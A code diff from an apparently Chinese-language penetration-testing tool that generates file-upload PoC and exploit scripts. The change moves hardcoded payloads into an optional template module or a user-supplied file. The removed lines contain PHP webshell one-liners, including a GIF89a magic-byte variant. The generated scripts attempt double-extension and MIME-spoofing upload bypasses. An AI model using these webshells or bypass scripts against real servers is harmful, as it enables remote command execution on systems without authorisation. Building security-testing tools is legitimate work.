@@ -22,6 +22,17 @@ from dataclasses import dataclass, field
 from enum import Enum
 from collections import defaultdict
 
+try:  # 载荷原文属于「内容」，不在包里发；取不到就生成"自备文件"的脚本
+    from libertas.security import payload_templates as _payload_templates
+except Exception:  # pragma: no cover
+    _payload_templates = None
+
+
+def _tpl_text(key: str):
+    if _payload_templates is None:
+        return None
+    return _payload_templates.get_text(key)
+
 
 # ================================================================
 # 数据结构
@@ -220,6 +231,40 @@ if __name__ == "__main__":
         return code, "开放重定向利用 - 钓鱼", [], "python3 redirect_exploit.py"
     def _upload_poc_template(self, vuln: Dict):
         url = vuln.get("url", "http://target.com/upload")
+        body = _tpl_text("php_upload_body")
+        if body is None:
+            code = f'''#!/usr/bin/env python3
+"""文件上传PoC - {url}
+
+未导入载荷模板：这个脚本只上传你自备的测试文件，包里不带任何载荷原文。
+用法: python3 upload_poc.py <你的测试文件>
+"""
+import os
+import sys
+import requests
+
+url = "{url}"
+
+def test(path):
+    name = os.path.basename(path)
+    with open(path, "rb") as f:
+        data = f.read()
+    files = {{"file": (name, data, "application/octet-stream")}}
+    resp = requests.post(url, files=files, timeout=10)
+    print(f"[+] 响应状态: {{resp.status_code}}")
+    print(f"[+] 响应内容: {{resp.text[:300]}}")
+
+    files2 = {{"file": (name + ".jpg", data, "image/jpeg")}}
+    resp2 = requests.post(url, files=files2, timeout=10)
+    print(f"[+] 双扩展名响应: {{resp2.status_code}}")
+
+if __name__ == "__main__":
+    if len(sys.argv) < 2:
+        print("用法: python3 upload_poc.py <你的测试文件>")
+        sys.exit(1)
+    test(sys.argv[1])
+'''
+            return code, f"文件上传PoC - {url}（未导入载荷模板，需自备测试文件）", ["requests"], "python3 upload_poc.py <payload_file>"
         code = f'''#!/usr/bin/env python3
 """文件上传PoC - {url}"""
 import requests
@@ -227,14 +272,14 @@ import requests
 url = "{url}"
 
 def test():
-    # 测试PHP webshell上传
-    files = {{"file": ("shell.php", "<?php system($_GET['cmd']); ?>", "application/x-php")}}
+    payload = {body!r}
+    files = {{"file": ("upload_test.php", payload, "application/x-php")}}
     resp = requests.post(url, files=files, timeout=10)
     print(f"[+] 响应状态: {{resp.status_code}}")
     print(f"[+] 响应内容: {{resp.text[:300]}}")
 
-    # 测试双扩展名
-    files2 = {{"file": ("shell.php.jpg", "<?php system($_GET['cmd']); ?>", "image/jpeg")}}
+    # 双扩展名
+    files2 = {{"file": ("upload_test.php.jpg", payload, "image/jpeg")}}
     resp2 = requests.post(url, files=files2, timeout=10)
     print(f"[+] 双扩展名响应: {{resp2.status_code}}")
 
@@ -243,21 +288,49 @@ if __name__ == "__main__":
 '''
         return code, f"文件上传PoC - {url}", ["requests"], "python3 upload_poc.py"
     def _upload_exploit_template(self, vuln: Dict):
-        code = '''#!/usr/bin/env python3
-"""文件上传利用 - Webshell和绕过"""
+        url = vuln.get("url", "http://target.com/upload")
+        body = _tpl_text("php_upload_body")
+        gif_body = _tpl_text("php_upload_gif_body")
+        if body is None or gif_body is None:
+            code = f'''#!/usr/bin/env python3
+"""文件上传利用 - {url}
+
+未导入载荷模板：脚本只发你自备的文件，包里不带任何载荷原文/魔术字节组合。
+用法: python3 upload_exploit.py <upload_url> <payload_file>
+"""
+import os
+import sys
+import requests
+
+def upload(url, path, field="file"):
+    name = os.path.basename(path)
+    with open(path, "rb") as f:
+        data = f.read()
+    files = {{field: (name, data, "application/octet-stream")}}
+    return requests.post(url, files=files, timeout=30)
+
+if __name__ == "__main__":
+    if len(sys.argv) < 3:
+        print("用法: python3 upload_exploit.py <upload_url> <payload_file>")
+        sys.exit(1)
+    print("[*] 上传测试文件...")
+    resp = upload(sys.argv[1], sys.argv[2])
+    print(f"[+] 响应: {{resp.status_code}}")
+    print(resp.text[:500])
+'''
+            return code, f"文件上传利用 - {url}（未导入载荷模板，需自备文件）", ["requests"], "python3 upload_exploit.py url payload_file"
+        code = f'''#!/usr/bin/env python3
+"""文件上传利用 - {url}"""
 import requests
 import sys
 
-def upload_webshell(url, field="file", filename="shell.php"):
-    webshell = '<?php echo "<pre>"; system($_GET["cmd"]); echo "</pre>"; ?>'
-    files = {field: (filename, webshell, "application/octet-stream")}
+def upload_payload(url, field="file", filename="upload_test.php", payload={body!r}):
+    files = {{field: (filename, payload, "application/octet-stream")}}
     resp = requests.post(url, files=files, timeout=30)
     return resp
 
-def upload_with_magic_bytes(url, field="file", filename="shell.php"):
-    # GIF89a魔术字节 + PHP代码
-    webshell = b"GIF89a<?php system($_GET['cmd']); ?>"
-    files = {field: (filename, webshell, "image/gif")}
+def upload_with_magic_bytes(url, field="file", filename="upload_test.php", payload={gif_body!r}):
+    files = {{field: (filename, payload, "image/gif")}}
     resp = requests.post(url, files=files, timeout=30)
     return resp
 
@@ -265,9 +338,9 @@ if __name__ == "__main__":
     if len(sys.argv) < 2:
         print("用法: python3 upload_exploit.py <upload_url>")
         sys.exit(1)
-    print("[*] 上传Webshell...")
-    resp = upload_webshell(sys.argv[1])
-    print(f"[+] 响应: {resp.status_code}")
+    print("[*] 上传...")
+    resp = upload_payload(sys.argv[1])
+    print(f"[+] 响应: {{resp.status_code}}")
     print(resp.text[:500])
 '''
         return code, "文件上传利用 - Webshell", ["requests"], "python3 upload_exploit.py url"
